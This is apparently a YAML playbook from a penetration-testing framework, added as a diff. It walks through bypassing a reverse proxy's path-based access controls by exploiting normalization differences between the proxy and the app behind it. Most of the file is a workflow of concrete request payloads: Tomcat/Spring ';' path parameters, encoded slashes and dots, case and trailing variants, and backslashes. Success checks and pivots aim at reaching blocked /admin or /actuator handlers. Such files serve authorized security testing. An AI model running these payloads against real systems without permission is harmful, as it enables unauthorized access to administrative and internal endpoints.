@@ -1,0 +1,138 @@
+schema_version: "1.1.0"
+id: proxy-app-path-normalization
+title: "Edge vs app path normalization: reach a path the proxy blocks"
+summary: >
+  When a reverse proxy or gateway blocks a path (/admin, /actuator, /internal) by matching
+  its OWN normalized view of the URL and then forwards the original bytes, the application
+  may normalize them differently and route to the blocked handler. Classic pairs: nginx or
+  a CDN in front of Tomcat/Jetty/Spring (";" path parameters: /x/..;/admin), proxies that do
+  not decode %2F while the app does, case-insensitive app routing behind a case-sensitive
+  rule, and trailing-slash, suffix or whitespace handling. Send paths raw: most HTTP clients
+  normalize dot segments before sending.
+category: web-appsec
+tags: [path-normalization, reverse-proxy, parser-differential, access-control, nginx, tomcat, spring]
+
+target:
+  kind: web
+  base_url_var: TARGET_URL
+
+surface:
+  description: >
+    Applies when a proxy or gateway sits in front of the app and refuses some path itself
+    (its own error page or format, not the app's), typically an admin, management or
+    internal prefix the app does not protect on its own.
+  required_signals:
+    - web.proxy.present
+    - access_control.function_level.enforced_at_edge
+
+variables:
+  - name: TARGET_URL
+    type: uri
+    external: true
+  - name: blocked_path
+    type: string
+    description: A path the edge refuses, e.g. /admin/users or /actuator/env.
+  - name: allowed_prefix
+    type: string
+    description: A prefix the edge forwards, e.g. /api or /static.
+  - name: app_stack
+    type: string
+    description: What the app behind the edge is (Tomcat/Spring, Node, Flask, ASP.NET), from its own error pages.
+
+workflow_start: fingerprint-layers
+steps:
+  - id: fingerprint-layers
+    intent: >
+      Tell the two layers apart. Compare the error page for a random path (the app's 404:
+      JSON, Whitelabel, Express "Cannot GET") with the page for the blocked path (often the
+      proxy's own HTML 403 with "nginx", "cloudflare", Envoy's "RBAC: access denied").
+      Different formats on one host mean the refusal comes from the edge. Identify the app
+      stack: it decides which normalization differs.
+    impact: read_only
+    consumes: [TARGET_URL]
+    payloads:
+      - "GET {{TARGET_URL}}/grimoire-404-probe   (the app's 404 format)"
+      - "GET {{TARGET_URL}}/admin   (the edge's refusal format?)"
+    captures:
+      - name: app_stack
+        from: response.body
+    pivots:
+      on_completion: [map-edge-blocks]
+
+  - id: map-edge-blocks
+    intent: >
+      List the paths the edge refuses and the prefixes it forwards. Check that the plain
+      forms are blocked consistently (/admin, //admin, /admin/, /./admin, /x/../admin):
+      the edge normalizes these, so they are controls, not bypasses.
+    impact: read_only
+    consumes: [TARGET_URL]
+    payloads:
+      - "GET /admin/users ; //admin/users ; /api/../admin/users   expect: edge 403 for all (controls)"
+    captures:
+      - name: blocked_path
+        from: derived
+      - name: allowed_prefix
+        from: derived
+    pivots:
+      on_completion: [normalization-variants]
+
+  - id: normalization-variants
+    intent: >
+      Send variants that the EDGE reads as something else (forwarded) and the APP resolves
+      to the blocked path. Pick by app stack first; send each path raw (curl --path-as-is, a
+      raw socket, or a client that does not normalize).
+    impact: noisy
+    consumes: [blocked_path, allowed_prefix, app_stack]
+    payloads:
+      - "Path parameters (Tomcat, Jetty, Spring, Undertow):  {{allowed_prefix}}/..;/admin/users   ;   /admin;/users   ;   /;/admin/users"
+      - "Encoded slash or dots (edge does not decode, app does):  {{allowed_prefix}}/..%2fadmin/users   ;   {{allowed_prefix}}/%2e%2e/admin/users"
+      - "Case (case-insensitive app routing: ASP.NET, IIS, some Spring configs):  /ADMIN/users   ;   /Admin/users"
+      - "Trailing forms the app trims:  /admin/users/   ;   /admin/users%20   ;   /admin/users%09   ;   /admin/users.json   (Spring suffix matching)"
+      - "Encoded first character:  /%61dmin/users   (edges that match before decoding)"
+      - "Backslash (IIS / some Node routers):  {{allowed_prefix}}\\..\\admin\\users"
+    success_indicators:
+      - kind: http
+        status: 200
+        match: "the blocked handler's content (the app's format), where the plain path got the edge's 403"
+        confidence: high
+        note: >
+          An app 404 means the variant got past the edge but the app did not resolve it to
+          the handler: keep the variant family and adjust (another prefix, one more ../).
+          An edge 403 means the edge saw through it.
+    pivots:
+      on_success: [verify]
+      on_failure: [done-negative]
+
+  - id: verify
+    intent: >
+      Repeat the working variant, confirm the content is the blocked handler's (not a
+      cached or default page), and try one more blocked path with the same variant.
+    impact: read_only
+    success_indicators:
+      - kind: http
+        status: 200
+        match: "blocked content returned again; the plain path is still refused"
+        confidence: high
+    pivots:
+      on_success: [done-positive]
+      on_failure: [done-negative]
+
+  - id: done-positive
+    intent: Terminal - the edge and the app normalize the path differently; a blocked handler is reachable.
+    impact: read_only
+
+  - id: done-negative
+    intent: >
+      Terminal - the edge normalizes like the app (or the app enforces access itself).
+      Reach it only after the variants for the identified app stack were all sent raw.
+    impact: read_only
+
+verified_against:
+  provenance: lab_verified
+  target_lab: labs/reference/proxy-app-path-normalization.lab.mjs
+  date: "2026-12-06"
+
+references:
+  - "Orange Tsai, Breaking Parser Logic (Black Hat USA 2018)"
+  - "RFC 3986 section 3.3 (path segments) and 5.2.4 (remove_dot_segments)"
+  - "CWE-436 (Interpretation Conflict), CWE-22"
